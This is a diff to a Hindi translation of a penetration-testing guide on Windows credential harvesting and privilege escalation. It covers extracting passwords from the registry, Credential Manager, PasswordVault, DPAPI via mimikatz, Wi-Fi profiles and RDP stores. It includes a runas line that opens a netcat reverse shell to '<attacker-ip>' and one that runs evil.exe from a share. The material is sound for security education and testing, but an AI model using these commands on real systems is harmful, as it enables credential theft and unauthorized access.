-`WSL` के अंदर Linux `root` होने से अपने-आप Windows Administrator अधिकार नहीं मिलते। यदि वर्तमान Windows पहचान किसी वितरण के फ़ाइल सिस्टम को पढ़ सकती है, तो shell-history फ़ाइलों (जिनमें `/root/.bash_history` भी शामिल है) की जाँच करें—इनमें ऐसे कमांड दर्ज हो सकते हैं जिनसे क्रेडेंशियल्स रिकॉर्ड हुए हों; privilege escalation के लिए अब भी उच्च-अधिकार वाले वैध खाते और अनुमत प्रमाणीकरण पथ की आवश्यकता होती है। `LocalState\rootfs` लेआउट पुराने WSL इंस्टॉलेशन पर लागू होता है; WSL 2 में वितरण आमतौर पर [`ext4.vhdx` virtual disk](https://learn.microsoft.com/en-us/windows/wsl/disk-space) में संग्रहीत होता है, इसलिए पहले वास्तविक वितरण और स्टोरेज पथ की पहचान करें। स्वचालित enumeration के दौरान history की सामग्री दिखाने से बचें।
+WSL के अंदर Linux का `root` होना अपने आप Windows Administrator अधिकार नहीं देता। यदि वर्तमान Windows पहचान किसी वितरण के फ़ाइल सिस्टम को पढ़ सकती है, तो शेल-इतिहास फ़ाइलों (जिसमें `/root/.bash_history` भी शामिल है) की समीक्षा करें कि कहीं उनमें ऐसे कमांड तो दर्ज नहीं हैं जिनसे क्रेडेंशियल रिकॉर्ड हुए हों; अधिकार-वृद्धि के लिए फिर भी उच्च-अधिकार वाले वैध खाते और अनुमत प्रमाणीकरण मार्ग की आवश्यकता होती है। `LocalState\rootfs` लेआउट पुराने WSL इंस्टॉलेशन पर लागू होता है; WSL 2 में वितरण आम तौर पर [`ext4.vhdx` वर्चुअल डिस्क](https://learn.microsoft.com/en-us/windows/wsl/disk-space) में संग्रहीत होता है, इसलिए पहले वास्तविक वितरण और संग्रहण पथ की पहचान करें। स्वचालित गणना के दौरान इतिहास की सामग्री दिखाने से बचें।
 
-## Windows क्रेडेंशियल्स
+## <span class="translation-source-anchor" id="windows-credentials"></span>Windows क्रेडेंशियल
 
-### Winlogon क्रेडेंशियल्स
+### <span class="translation-source-anchor" id="winlogon-credentials"></span>Winlogon क्रेडेंशियल
 
 ```bash
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\Currentversion\Winlogon" 2>nul | findstr /i "DefaultDomainName DefaultUserName DefaultPassword AltDefaultDomainName AltDefaultUserName AltDefaultPassword LastUsedUsername"
@@ -1389,18 +1391,18 @@ reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDef
 reg query "HKLM\SOFTWARE\Microsoft\Windows NT\CurrentVersion\Winlogon" /v AltDefaultPassword
 ```
 
-`DefaultUserName` और `DefaultDomainName` को account context मानें, credentials नहीं। गैर-खाली `DefaultPassword` या `AltDefaultPassword` मान plaintext registry finding है। अगर `AutoAdminLogon=1` है, लेकिन कोई plaintext password पढ़ा नहीं जा सकता, तो यह केवल एक सुराग है: [Sysinternals Autologon password को LSA secret के रूप में स्टोर कर सकता है](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), और सामान्य registry reads से यह साबित नहीं होता कि वह secret मौजूद है या उसे पुनः प्राप्त किया जा सकता है। Credential exposure की रिपोर्ट करने से पहले access rights और वास्तविक logon configuration की समीक्षा करें।
+`DefaultUserName` और `DefaultDomainName` को खाता-संदर्भ मानें, क्रेडेंशियल नहीं। गैर-रिक्त `DefaultPassword` या `AltDefaultPassword` मान रजिस्ट्री में सादे-पाठ में मौजूद जानकारी का निष्कर्ष है। यदि `AutoAdminLogon=1` है, लेकिन कोई सादा-पाठ पासवर्ड पढ़ा नहीं जा सकता, तो यह केवल एक सुराग है: [Sysinternals Autologon पासवर्ड को LSA सीक्रेट के रूप में संग्रहीत कर सकता है](https://learn.microsoft.com/en-us/sysinternals/downloads/autologon), और सामान्य रजिस्ट्री रीड से यह साबित नहीं होता कि वह सीक्रेट मौजूद है या उसे प्राप्त किया जा सकता है। क्रेडेंशियल उजागर होने की सूचना देने से पहले पहुँच-अधिकारों और वास्तविक लॉगऑन कॉन्फ़िगरेशन की समीक्षा करें।
 
-### Credentials manager / Windows vault
+### <span class="translation-source-anchor" id="credentials-manager--windows-vault"></span>क्रेडेंशियल मैनेजर / Windows वॉल्ट
 
-[https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup> से\
-Windows Vault, servers, websites और अन्य programs के लिए user credentials स्टोर करता है, जिनका इस्तेमाल **Windows** **users को अपने-आप लॉग इन करने** के लिए कर सकता है। पहले सुनने में ऐसा लग सकता है कि users Facebook, Twitter या Gmail जैसी sites के credentials स्टोर कर सकते हैं और browsers अपने-आप लॉग इन कर सकते हैं, लेकिन यह इस तरह काम नहीं करता।
+से [https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault](https://www.neowin.net/news/windows-7-exploring-credential-manager-and-windows-vault)<sup>[[34]](#references)</sup>\
+Windows Vault सर्वर, वेबसाइटों और अन्य प्रोग्रामों के लिए उपयोगकर्ता क्रेडेंशियल संग्रहीत करता है, जिनका उपयोग **Windows** **उपयोगकर्ताओं को स्वचालित रूप से लॉग इन करने** के लिए कर सकता है। पहली नज़र में ऐसा लग सकता है कि उपयोगकर्ता Facebook, Twitter या Gmail जैसी साइटों के क्रेडेंशियल संग्रहीत कर सकते हैं और ब्राउज़र से स्वचालित रूप से लॉग इन करवा सकते हैं, लेकिन यह ऐसे काम नहीं करता।
 
-Windows Vault ऐसे credentials स्टोर करता है जिनका इस्तेमाल Windows users को अपने-आप लॉग इन करने के लिए कर सकता है। इसका मतलब है कि **किसी resource** (server या website) को access करने के लिए credentials की ज़रूरत वाला कोई भी **Windows application इस Credential Manager** और Windows Vault का इस्तेमाल कर सकता है और हर बार users से username और password दर्ज करवाने के बजाय दिए गए credentials का उपयोग कर सकता है।
+Windows Vault ऐसे क्रेडेंशियल संग्रहीत करता है जिनसे Windows उपयोगकर्ताओं को स्वचालित रूप से लॉग इन कर सकता है, यानी कोई भी **Windows एप्लिकेशन जिसे किसी संसाधन तक पहुँचने के लिए क्रेडेंशियल चाहिए** (सर्वर या वेबसाइट) **इस Credential Manager** और Windows Vault का उपयोग कर सकता है और उपयोगकर्ताओं के हर बार उपयोगकर्ता नाम और पासवर्ड दर्ज करने के बजाय दिए गए क्रेडेंशियल इस्तेमाल कर सकता है।
 
-जब तक applications, Credential Manager के साथ interact नहीं करते, मुझे नहीं लगता कि वे किसी दिए गए resource के credentials का उपयोग कर सकते हैं। इसलिए, अगर आपका application vault का उपयोग करना चाहता है, तो उसे किसी तरह **credential manager के साथ communicate करके उस resource के credentials** को default storage vault से माँगना चाहिए।
+जब तक एप्लिकेशन Credential Manager के साथ इंटरैक्ट नहीं करते, मुझे नहीं लगता कि वे किसी दिए गए संसाधन के क्रेडेंशियल इस्तेमाल कर सकते हैं। इसलिए, यदि आपका एप्लिकेशन वॉल्ट का उपयोग करना चाहता है, तो उसे किसी तरह **क्रेडेंशियल मैनेजर से संवाद करके डिफ़ॉल्ट संग्रहण वॉल्ट से उस संसाधन के क्रेडेंशियल माँगने** चाहिए।
 
-Machine पर स्टोर किए गए credentials की सूची देखने के लिए `cmdkey` का उपयोग करें।
+मशीन पर संग्रहीत क्रेडेंशियल सूचीबद्ध करने के लिए `cmdkey` का उपयोग करें।
 
 ```bash
 cmdkey /list
@@ -1410,25 +1412,25 @@ Currently stored credentials:
  User: WORKGROUP\Administrator
 ```
 
-फिर आप सहेजे गए credentials का उपयोग करने के लिए `/savecred` विकल्प के साथ `runas` का उपयोग कर सकते हैं। निम्न उदाहरण SMB share के ज़रिए एक remote binary को कॉल करता है।
+फिर सहेजे गए क्रेडेंशियल इस्तेमाल करने के लिए `runas` को `/savecred` विकल्प के साथ उपयोग कर सकते हैं। निम्न उदाहरण SMB शेयर के माध्यम से रिमोट बाइनरी चलाता है।
 
 ```bash
 runas /savecred /user:WORKGROUP\Administrator "\\10.XXX.XXX.XXX\SHARE\evil.exe"
 ```
 
-प्रदान किए गए क्रेडेंशियल्स के सेट के साथ `runas` का उपयोग करना।
+दिए गए क्रेडेंशियल के सेट के साथ `runas` का उपयोग करना।
 
 ```bash
 C:\Windows\System32\runas.exe /env /noprofile /user:<username> <password> "c:\users\Public\nc.exe -nc <attacker-ip> 4444 -e cmd.exe"
 ```
 
-ध्यान दें कि mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html), या [Empire Powershells module](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1) से भी यह किया जा सकता है।
+ध्यान दें कि mimikatz, lazagne, [credentialfileview](https://www.nirsoft.net/utils/credentials_file_view.html), [VaultPasswordView](https://www.nirsoft.net/utils/vault_password_view.html), या [Empire Powershells मॉड्यूल](https://github.com/EmpireProject/Empire/blob/master/data/module_source/credentials/dumpCredStore.ps1) से।
 
-### UWP PasswordVault / Credential Locker
+### <span class="translation-source-anchor" id="uwp-passwordvault--credential-locker"></span>UWP PasswordVault / क्रेडेंशियल लॉकर
 
-आधुनिक Windows UWP एप्लिकेशन, Microsoft Edge और आधुनिक सिस्टम सेवाएँ authentication tokens और plaintext passwords को Universal Windows Platform (UWP) `PasswordVault` में संग्रहीत करती हैं (इसे `vaultcmd` में `Web Credentials` के रूप में भी दिखाया जाता है)। यह storage space session-isolated होता है और इसे administrative या `SeDebugPrivilege` अधिकारों के बिना native तरीके से decrypt किया जा सकता है।
+आधुनिक Windows UWP अनुप्रयोग, Microsoft Edge और आधुनिक सिस्टम सेवाएँ प्रमाणीकरण टोकन और सादे-पाठ पासवर्ड Universal Windows Platform (UWP) `PasswordVault` में संग्रहीत करती हैं (जो `vaultcmd` में `Web Credentials` के रूप में भी उपलब्ध है)। यह संग्रहण स्थान सत्र-अलगाव वाला है और इसे प्रशासनिक या `SeDebugPrivilege` अधिकारों के बिना मूल रूप से डिक्रिप्ट किया जा सकता है।
 
-सभी संग्रहीत usernames और plaintext passwords को तुरंत dump और decrypt करने के लिए उपयोगकर्ता के सक्रिय session में यह PowerShell command चलाएँ:
+संग्रहीत सभी उपयोगकर्ता नामों और सादे-पाठ पासवर्ड को तुरंत निकालने और डिक्रिप्ट करने के लिए, उपयोगकर्ता के सक्रिय सत्र में यह PowerShell कमांड चलाएँ:
 
 ```ps1
 [void][Windows.Security.Credentials.PasswordVault,Windows.Security.Credentials,ContentType=WindowsRuntime]; $v = New-Object Windows.Security.Credentials.PasswordVault; $v.RetrieveAll() | ForEach-Object { try { $_.RetrievePassword(); $_ } catch {} } | Select-Object Resource, UserName, Password | Format-List
@@ -1436,20 +1438,20 @@ C:\Windows\System32\runas.exe /env /noprofile /user:<username> <password> "c:\us
 
 ### DPAPI
 
-**Data Protection API (DPAPI)** डेटा के सममित एन्क्रिप्शन का तरीका प्रदान करता है। इसका उपयोग मुख्य रूप से Windows ऑपरेटिंग सिस्टम में असममित निजी कुंजियों के सममित एन्क्रिप्शन के लिए किया जाता है। इस एन्क्रिप्शन में entropy बढ़ाने के लिए उपयोगकर्ता या सिस्टम के secret का उपयोग किया जाता है।
+**Data Protection API (DPAPI)** डेटा के सममित एन्क्रिप्शन की एक विधि प्रदान करता है। इसका उपयोग मुख्यतः Windows ऑपरेटिंग सिस्टम में असममित निजी कुंजियों के सममित एन्क्रिप्शन के लिए किया जाता है। यह एन्क्रिप्शन एन्ट्रॉपी में महत्वपूर्ण योगदान देने के लिए उपयोगकर्ता या सिस्टम के रहस्य का लाभ उठाता है।
 
-**DPAPI, उपयोगकर्ता के login secrets से प्राप्त सममित कुंजी के ज़रिए कुंजियों को एन्क्रिप्ट करता है**। सिस्टम एन्क्रिप्शन के मामलों में, यह सिस्टम के domain authentication secrets का उपयोग करता है।
+**DPAPI, उपयोगकर्ता के लॉगिन रहस्यों से प्राप्त सममित कुंजी के माध्यम से कुंजियों का एन्क्रिप्शन सक्षम करता है**। सिस्टम एन्क्रिप्शन वाले मामलों में, यह सिस्टम के डोमेन प्रमाणीकरण रहस्यों का उपयोग करता है।
 
-DPAPI का उपयोग करके एन्क्रिप्ट की गई उपयोगकर्ता RSA कुंजियाँ `%APPDATA%\Microsoft\Protect\{SID}` डायरेक्टरी में संग्रहीत होती हैं, जहाँ `{SID}` उपयोगकर्ता के [Security Identifier](https://en.wikipedia.org/wiki/Security_Identifier) को दर्शाता है। **DPAPI कुंजी, जो उसी फ़ाइल में उपयोगकर्ता की निजी कुंजियों की सुरक्षा करने वाली master key के साथ रखी जाती है**, आम तौर पर 64 bytes के random data से बनी होती है। (ध्यान दें कि इस डायरेक्टरी तक पहुँच प्रतिबंधित है, इसलिए CMD में `dir` कमांड से इसकी सामग्री सूचीबद्ध नहीं की जा सकती; हालाँकि, PowerShell के ज़रिए इसे सूचीबद्ध किया जा सकता है।)
+DPAPI का उपयोग करके एन्क्रिप्ट की गई उपयोगकर्ता RSA कुंजियाँ `%APPDATA%\Microsoft\Protect\{SID}` निर्देशिका में संग्रहीत होती हैं, जहाँ `{SID}` उपयोगकर्ता के [सुरक्षा पहचानकर्ता](https://en.wikipedia.org/wiki/Security_Identifier) को दर्शाता है। **DPAPI कुंजी, जो उसी फ़ाइल में उपयोगकर्ता की निजी कुंजियों की सुरक्षा करने वाली मास्टर कुंजी के साथ रखी होती है**, आमतौर पर 64 बाइट के यादृच्छिक डेटा से बनी होती है। (ध्यान दें कि इस निर्देशिका तक पहुँच प्रतिबंधित है, जिससे CMD में `dir` कमांड के ज़रिए इसकी सामग्री की सूची देखना संभव नहीं होता, हालाँकि PowerShell के माध्यम से सूची देखी जा सकती है)।
 
 ```bash
 Get-ChildItem  C:\Users\USER\AppData\Roaming\Microsoft\Protect\
 Get-ChildItem  C:\Users\USER\AppData\Local\Microsoft\Protect\
 ```
 
-आप इसे decrypt करने के लिए उचित arguments (`/pvk` या `/rpc`) के साथ **mimikatz module** `dpapi::masterkey` का उपयोग कर सकते हैं।
+इसे डिक्रिप्ट करने के लिए, उपयुक्त आर्ग्युमेंट (`/pvk` या `/rpc`) के साथ **mimikatz मॉड्यूल** `dpapi::masterkey` का उपयोग किया जा सकता है।
 
-**master password से सुरक्षित credentials files** आमतौर पर यहाँ स्थित होती हैं:
+**मास्टर पासवर्ड से सुरक्षित क्रेडेंशियल फ़ाइलें** आमतौर पर यहाँ स्थित होती हैं:
 
 ```bash
 dir C:\Users\username\AppData\Local\Microsoft\Credentials\
@@ -1458,20 +1460,21 @@ Get-ChildItem -Hidden C:\Users\username\AppData\Local\Microsoft\Credentials\
 Get-ChildItem -Hidden C:\Users\username\AppData\Roaming\Microsoft\Credentials\
 ```
 
-आप उचित `/masterkey` के साथ decrypt करने के लिए **mimikatz module** `dpapi::cred` का उपयोग कर सकते हैं।\
-यदि आपके पास root access है, तो `sekurlsa::dpapi` module से **memory** से कई **DPAPI** **masterkeys** **extract** कर सकते हैं।
+डिक्रिप्ट करने के लिए, उपयुक्त `/masterkey` के साथ **mimikatz मॉड्यूल** `dpapi::cred` का उपयोग किया जा सकता है।\
+यदि आपके पास रूट अधिकार हैं, तो `sekurlsa::dpapi` मॉड्यूल से **मेमोरी** में मौजूद अनेक DPAPI **मास्टर कुंजियाँ** **निकाली** जा सकती हैं।
+
 
 {{#ref}}
 dpapi-extracting-passwords.md
 {{#endref}}
 
-### PowerShell Credentials
+### <span class="translation-source-anchor" id="powershell-credentials"></span>PowerShell क्रेडेंशियल
 
-**PowerShell credentials** का उपयोग अक्सर **scripting** और automation tasks में encrypted credentials को सुविधाजनक तरीके से store करने के लिए किया जाता है। ये credentials **DPAPI** का उपयोग करके सुरक्षित किए जाते हैं, जिसका आम तौर पर अर्थ है कि इन्हें केवल उसी user द्वारा उसी computer पर decrypt किया जा सकता है जिस पर ये बनाए गए थे।
+**PowerShell क्रेडेंशियल** का उपयोग अक्सर **स्क्रिप्टिंग** और स्वचालन कार्यों में एन्क्रिप्ट किए गए क्रेडेंशियल सुविधाजनक रूप से संग्रहीत करने के लिए किया जाता है। क्रेडेंशियल **DPAPI** द्वारा सुरक्षित होते हैं, जिसका आमतौर पर अर्थ है कि उन्हें केवल उसी कंप्यूटर पर वही उपयोगकर्ता डिक्रिप्ट कर सकता है जिस पर वे बनाए गए थे।
 
-किसी exported credential का filename या `.xml` path कुछ भी हो सकता है। जब कोई script या file inventory इसकी ओर संकेत करे, तो `C:\Users` मान लेने के बजाय account की वास्तविक profile directory पता करें: [Windows profiles को अन्य स्थानों पर रख सकता है](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory)। किसी file का पढ़ने योग्य होना केवल एक सुराग है; [Windows का `Export-Clixml` encrypted credential को export करने वाले user और computer से जोड़ता है](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), और recovered account के पास इच्छित service के लिए अलग से valid rights होने चाहिए। नियमित enumeration के दौरान encrypted या plaintext values दिखाए बिना पहले paths और ACLs की जाँच करें।
+निर्यात किए गए क्रेडेंशियल का फ़ाइल नाम मनमाना हो सकता है या उसका पथ `.xml` हो सकता है। जब किसी स्क्रिप्ट या फ़ाइल सूची में ऐसा कोई क्रेडेंशियल मिले, तो `C:\Users` मान लेने के बजाय खाते की वास्तविक प्रोफ़ाइल निर्देशिका पता करें: [Windows प्रोफ़ाइलों को किसी दूसरी जगह रख सकता है](https://learn.microsoft.com/en-us/windows/win32/shell/profiles-directory)। पढ़ी जा सकने वाली फ़ाइल केवल एक सुराग है; [Windows का `Export-Clixml` एन्क्रिप्ट किए गए क्रेडेंशियल को निर्यात करने वाले उपयोगकर्ता और कंप्यूटर से बाँधता है](https://learn.microsoft.com/en-us/powershell/module/microsoft.powershell.utility/export-clixml), और पुनर्प्राप्त किए गए किसी भी खाते के पास लक्षित सेवा पर अलग से वैध अधिकार होने चाहिए। नियमित गणना के दौरान एन्क्रिप्ट किए गए या सादे-पाठ मानों को प्रदर्शित किए बिना, पहले पथों और ACL की जाँच करें।
 
-किसी file में मौजूद PS credentials को **decrypt** करने के लिए यह करें:
+फ़ाइल में मौजूद PS क्रेडेंशियल को **डिक्रिप्ट** करने के लिए आप यह कर सकते हैं:
 
 ```bash
 PS C:\> $credential = Import-Clixml -Path 'C:\pass.xml'
@@ -1484,7 +1487,7 @@ PS C:\htb> $credential.GetNetworkCredential().password
 JustAPWD!
 ```
 
-### Wifi
+### <span class="translation-source-anchor" id="wifi"></span>वाई-फ़ाई
 
 ```bash
 #List saved Wifi using
@@ -1495,46 +1498,46 @@ netsh wlan show profile <SSID> key=clear
 cls & echo. & for /f "tokens=3,* delims=: " %a in ('netsh wlan show profiles ^| find "Profile "') do @echo off > nul & (netsh wlan show profiles name="%b" key=clear | findstr "SSID Cipher Content" | find /v "Number" & echo.) & @echo on*
 ```
 
-### सहेजे गए RDP कनेक्शन
+### <span class="translation-source-anchor" id="saved-rdp-connections"></span>सहेजे गए RDP कनेक्शन
 
-आप इन्हें `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers`\  
-और `HKCU\Software\Microsoft\Terminal Server Client\Servers\` में पा सकते हैं।
+आप उन्हें `HKEY_USERS\<SID>\Software\Microsoft\Terminal Server Client\Servers\`\
+ पर और `HKCU\Software\Microsoft\Terminal Server Client\Servers\` में पा सकते हैं
 
-### हाल ही में चलाए गए कमांड
+### <span class="translation-source-anchor" id="recently-run-commands"></span>हाल ही में चलाए गए कमांड
 
 ```
 HCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 HKCU\<SID>\SOFTWARE\Microsoft\Windows\CurrentVersion\Explorer\RunMRU
 ```
 
-### **रिमोट डेस्कटॉप क्रेडेंशियल मैनेजर**
+### <span class="translation-source-anchor" id="remote-desktop-credential-manager"></span>**रिमोट डेस्कटॉप क्रेडेंशियल मैनेजर**
 
 ```
 %localappdata%\Microsoft\Remote Desktop Connection Manager\RDCMan.settings
 ```
 
-**Mimikatz** के `dpapi::rdg` module का उपयोग उचित `/masterkey` के साथ **किसी भी .rdg फ़ाइल को decrypt करने** के लिए करें\
-आप Mimikatz के `sekurlsa::dpapi` module से memory में मौजूद **कई DPAPI masterkeys extract कर सकते हैं**
+उपयुक्त `/masterkey` के साथ **Mimikatz** मॉड्यूल `dpapi::rdg` का उपयोग करके **किसी भी .rdg फ़ाइल को डिक्रिप्ट करें**\
+Mimikatz मॉड्यूल `sekurlsa::dpapi` से आप मेमोरी से **कई DPAPI मास्टरकी निकाल सकते हैं**
 
-**mRemoteNG एक अलग connection store का उपयोग करता है।** `%APPDATA%\mRemoteNG` और user Documents में मौजूद पढ़े जा सकने वाले XML का निरीक्षण करें, जिसमें `config.xml` जैसे साधारण नामों वाली फ़ाइलें भी शामिल हैं। किसी XML फ़ाइल को credential lead मानने से पहले connection schema और encrypted `Password` attributes की पहचान करें। संग्रहित value, DPAPI/RDCMan password नहीं है; इसे recover करना फ़ाइल की encryption settings और इस बात पर निर्भर करता है कि custom master password का उपयोग किया गया था या नहीं। व्यापक enumeration के दौरान encrypted values को print करने से बचें।
+**mRemoteNG एक अलग कनेक्शन स्टोर का उपयोग करता है।** `%APPDATA%\mRemoteNG` और उपयोगकर्ता के Documents में पढ़े जा सकने वाले XML की जाँच करें, जिनमें `config.xml` जैसे सामान्य नाम वाली फ़ाइलें भी शामिल हैं। किसी XML फ़ाइल को क्रेडेंशियल संबंधी सुराग मानने से पहले कनेक्शन स्कीमा और एन्क्रिप्ट किए गए `Password` एट्रिब्यूट की पहचान करें। संग्रहीत मान DPAPI/RDCMan पासवर्ड नहीं है; इसे पुनर्प्राप्त करना फ़ाइल की एन्क्रिप्शन सेटिंग और इस बात पर निर्भर करता है कि कस्टम मास्टर पासवर्ड का उपयोग किया गया था या नहीं। व्यापक खोज के दौरान एन्क्रिप्ट किए गए मानों को प्रिंट करने से बचें।
 
-**Remote Desktop Plus profile exports** भी user directories या साझा administration folder में पढ़े जा सकने वाले रूप में मौजूद हो सकते हैं। पुराने `profiles.xml` export में `ProfileName`, `Password`, और `Secure` elements वाली `Data/Profile` entries होती हैं। गैर-रिक्त password element को credential lead मानें, लेकिन उसे print न करें और न ही यह मानें कि वह plaintext है: [vendor के अनुसार](https://www.donkz.nl/), profile protection बनाने वाले account और computer से बंधी हो सकती है, या कम सख्ती से configure की गई हो सकती है। इस पर निर्भर होने से पहले फ़ाइल का स्रोत और recovery की शर्तें सत्यापित करें।
+**Remote Desktop Plus प्रोफ़ाइल एक्सपोर्ट** भी उपयोगकर्ता निर्देशिकाओं या साझा प्रशासन फ़ोल्डर में पढ़ने योग्य हो सकते हैं। पुराने `profiles.xml` एक्सपोर्ट में `Data/Profile` प्रविष्टियाँ होती हैं, जिनमें `ProfileName`, `Password` और `Secure` एलिमेंट शामिल होते हैं। गैर-रिक्त पासवर्ड एलिमेंट को क्रेडेंशियल संबंधी सुराग मानें, लेकिन उसे प्रिंट न करें और न ही यह मानें कि वह सादा टेक्स्ट है: [विक्रेता के नोट्स](https://www.donkz.nl/) के अनुसार, प्रोफ़ाइल सुरक्षा को उसे बनाने वाले खाते और कंप्यूटर से जोड़ा जा सकता है, या कम सख्त तरीके से कॉन्फ़िगर किया जा सकता है। उस पर भरोसा करने से पहले फ़ाइल के स्रोत और पुनर्प्राप्ति की शर्तों की पुष्टि करें।
 
-### Sticky Notes
+### <span class="translation-source-anchor" id="sticky-notes"></span>स्टिकी नोट्स
 
-लोग अक्सर Windows workstations पर StickyNotes app का उपयोग **passwords** और अन्य जानकारी **सहेजने** के लिए करते हैं, यह समझे बिना कि यह एक database file है। यह फ़ाइल `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` पर मौजूद होती है और इसे खोजना तथा जाँचना हमेशा उपयोगी होता है।
+लोग अक्सर Windows वर्कस्टेशन पर StickyNotes ऐप का उपयोग **पासवर्ड सहेजने** और अन्य जानकारी रखने के लिए करते हैं, यह जाने बिना कि यह एक डेटाबेस फ़ाइल है। यह फ़ाइल `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` पर स्थित है और इसे खोजना और जाँचना हमेशा उचित है।
 
-लोग कभी-कभी sticky-note applications में passwords और अन्य जानकारी सहेजते हैं। Microsoft का packaged Sticky Notes app आम तौर पर notes को `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` पर संग्रहित करता है; पुराने या अलग apps अन्य user-profile stores, जैसे LevelDB, का उपयोग कर सकते हैं। SQLite फ़ाइल न मिलने को notes की अनुपस्थिति मानने से पहले installed app और storage format की पहचान करें।
+लोग कभी-कभी स्टिकी नोट ऐप्लिकेशन में पासवर्ड और अन्य जानकारी सहेजते हैं। Microsoft का पैकेज्ड Sticky Notes ऐप आम तौर पर नोट्स को `C:\Users\<user>\AppData\Local\Packages\Microsoft.MicrosoftStickyNotes_8wekyb3d8bbwe\LocalState\plum.sqlite` पर संग्रहीत करता है; पुराने या अलग ऐप LevelDB सहित अन्य उपयोगकर्ता-प्रोफ़ाइल स्टोर का उपयोग कर सकते हैं। नोट्स न होने का निष्कर्ष निकालने के लिए SQLite फ़ाइल न मिलने को आधार मानने से पहले इंस्टॉल किए गए ऐप और स्टोरेज फ़ॉर्मैट की पहचान करें।
 
-यदि Sticky Notes SQLite write-ahead logging का उपयोग कर रहा है, तो केवल `plum.sqlite` की copy में हाल ही में commit किए गए notes छूट सकते हैं। Database की एक सुसंगत copy के साथ संबंधित `plum.sqlite-wal` रखें, और उपलब्ध होने पर `plum.sqlite-shm` भी शामिल करें; shared-memory index को फिर से बनाया जा सकता है, लेकिन WAL database की persistent state का हिस्सा है। [SQLite का WAL दस्तावेज़](https://www.sqlite.org/wal.html) देखें। Account name या password वाला note केवल एक credential lead है: account, अनुमत access और password reuse को अलग से सत्यापित करें। Encrypted password-manager record से higher-privilege login स्थापित करने से पहले उसकी वास्तविक decryption key और application-specific interpretation भी आवश्यक हैं।
+यदि Sticky Notes SQLite write-ahead logging का उपयोग कर रहा है, तो केवल `plum.sqlite` की कॉपी में हाल ही में कमिट किए गए नोट्स छूट सकते हैं। `plum.sqlite-wal` को डेटाबेस की एक सुसंगत कॉपी के साथ रखें, और उपलब्ध होने पर `plum.sqlite-shm` भी शामिल करें; साझा-मेमोरी इंडेक्स को फिर से बनाया जा सकता है, लेकिन WAL डेटाबेस की स्थायी स्थिति का हिस्सा है। [SQLite का WAL दस्तावेज़](https://www.sqlite.org/wal.html) देखें। किसी खाते का नाम या पासवर्ड रखने वाला नोट केवल एक संभावित क्रेडेंशियल का संकेत है: खाते, अनुमत पहुँच और पासवर्ड के पुनः उपयोग की अलग-अलग पुष्टि करें। एन्क्रिप्ट किए गए पासवर्ड-मैनेजर रिकॉर्ड के लिए उच्च विशेषाधिकार वाले लॉगिन की पुष्टि करने से पहले उसकी वास्तविक डिक्रिप्शन कुंजी और ऐप्लिकेशन-विशिष्ट व्याख्या भी आवश्यक है।
 
 ### AppCmd.exe
 
-**ध्यान दें कि AppCmd.exe से passwords recover करने के लिए आपको Administrator होना और High Integrity level पर चलाना आवश्यक है।**\
-**AppCmd.exe** `%systemroot%\system32\inetsrv\` directory में स्थित है।\
-यदि यह फ़ाइल मौजूद है, तो संभव है कि कुछ **credentials** configure किए गए हों और उन्हें **recover** किया जा सके।
+**ध्यान दें कि AppCmd.exe से पासवर्ड पुनर्प्राप्त करने के लिए आपको Administrator होना और High Integrity स्तर पर चलाना आवश्यक है।**\
+**AppCmd.exe** , `%systemroot%\system32\inetsrv\` डायरेक्टरी में स्थित है।\
+यदि यह फ़ाइल मौजूद है, तो संभव है कि कुछ **क्रेडेंशियल** कॉन्फ़िगर किए गए हों और उन्हें **पुनर्प्राप्त** किया जा सके।
 
-यह code [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1) से लिया गया था:
+यह कोड [**PowerUP**](https://github.com/PowerShellMafia/PowerSploit/blob/master/Privesc/PowerUp.ps1) से निकाला गया था:
 
 ```bash
 function Get-ApplicationHost {
@@ -1616,8 +1619,8 @@ function Get-ApplicationHost {
 
 ### SCClient / SCCM
 
-जाँचें कि `C:\Windows\CCM\SCClient.exe` मौजूद है या नहीं .\
-Installers **SYSTEM privileges के साथ run होते हैं**, और कई **DLL Sideloading के प्रति संवेदनशील हैं (जानकारी: ** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**).**
+जाँचें कि `C:\Windows\CCM\SCClient.exe` मौजूद है या नहीं।\
+इंस्टॉलर **SYSTEM विशेषाधिकारों के साथ चलाए जाते हैं**, कई में **DLL साइडलोडिंग की कमज़ोरियाँ हैं (जानकारी यहाँ से** [**https://github.com/enjoiz/Privesc**](https://github.com/enjoiz/Privesc)**)।**
 
 ```bash
 $result = Get-WmiObject -Namespace "root\ccm\clientSDK" -Class CCM_Application -Property * | select Name,SoftwareVersion
@@ -1625,79 +1628,79 @@ if ($result) { $result }
 else { Write "Not Installed." }
 ```
 
-## फ़ाइलें और Registry (क्रेडेंशियल)
+## <span class="translation-source-anchor" id="files-and-registry-credentials"></span>फ़ाइलें और रजिस्ट्री (क्रेडेंशियल)
 
-### Support-tool registry credential artifacts
+### <span class="translation-source-anchor" id="support-tool-registry-credential-artifacts"></span>सहायता टूल की रजिस्ट्री में मौजूद क्रेडेंशियल-संबंधी आर्टिफ़ैक्ट
 
